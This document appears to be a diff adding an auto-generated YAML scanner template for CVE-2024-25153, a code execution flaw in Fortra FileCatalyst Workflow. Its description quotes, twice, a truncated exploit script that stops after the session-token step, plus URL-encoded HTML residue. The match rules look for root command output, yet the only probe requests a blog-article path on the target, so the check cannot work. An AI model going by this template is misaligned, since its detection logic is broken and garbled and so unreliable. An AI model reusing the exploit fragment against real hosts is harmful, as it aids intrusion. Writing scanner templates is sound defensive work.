@@ -1,0 +1,122 @@
+Id:
+VulnIde: 'vuln-Tss-4992'
+Name: 'Fortra FileCatalyst Workflow远程代码执行漏漏洞(CVE-2024-25153)'
+CVEId: 'CVE-2024-25153'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/blog/cve-2024-25153-remote-code-execution-in-fortra-filecatalyst'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Fortra FileCatalyst Workflow远程代码执行漏漏洞(CVE-2024-25153)
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3E#!/usr/bin/python3
+  """
+  Exploit for CVE-2024-25153: Remote Code Execution in Fortra FileCatalyst Workflow 5.x, before 5.1.6 Build 114
+  Full details can be found at https://labs.nettitude.com/blog/cve-2024-25153-remote-code-execution-in-fortra-filecatalyst
+  Usage: CVE-2024-25153.py --host {hostname} --port {port} --url {url} --cmd {command}
+  """
+  import requests
+  import argparse
+  import re
+  import uuid
+  import urllib.parse
+  def exploit(host, port, url, cmd, secret):
+   s = requests.Session()
+   try:
+   session_response = s.get(f"{host}:{port}/{url}")
+   # Find session token
+   session_pattern = "\/workflow\/jsp\/logon.jsp;jsessionid=[A-Za-z0-9]+"
+   if(re.search(session_pattern,session_response.text) is None):
+   print("[-] => Error getting session token. Check the -u parameter is correct.")
+   return
+   # Redirect to main login
+   redirect = re.findall(session_pattern, session_response.text)[0]
+   redirect_response = s.get(f"{host}:{port}{redirect}")
+   # Perform anonymo
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-6462）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106462
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Fortra FileCatalyst Workflow远程代码执行漏漏洞(CVE-2024-25153)
+    Description: |
+      【语料描述】Fortra FileCatalyst Workflow远程代码执行漏漏洞(CVE-2024-25153)
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3E#!/usr/bin/python3
+      """
+      Exploit for CVE-2024-25153: Remote Code Execution in Fortra FileCatalyst Workflow 5.x, before 5.1.6 Build 114
+      Full details can be found at https://labs.nettitude.com/blog/cve-2024-25153-remote-code-execution-in-fortra-filecatalyst
+      Usage: CVE-2024-25153.py --host {hostname} --port {port} --url {url} --cmd {command}
+      """
+      import requests
+      import argparse
+      import re
+      import uuid
+      import urllib.parse
+      def exploit(host, port, url, cmd, secret):
+       s = requests.Session()
+       try:
+       session_response = s.get(f"{host}:{port}/{url}")
+       # Find session token
+       session_pattern = "\/workflow\/jsp\/logon.jsp;jsessionid=[A-Za-z0-9]+"
+       if(re.search(session_pattern,session_response.text) is None):
+       print("[-] => Error getting session token. Check the -u parameter is correct.")
+       return
+       # Redirect to main login
+       redirect = re.findall(session_pattern, session_response.text)[0]
+       redirect_response = s.get(f"{host}:{port}{redirect}")
+       # Perform anonymo
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-6462）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-6462)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-6462). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
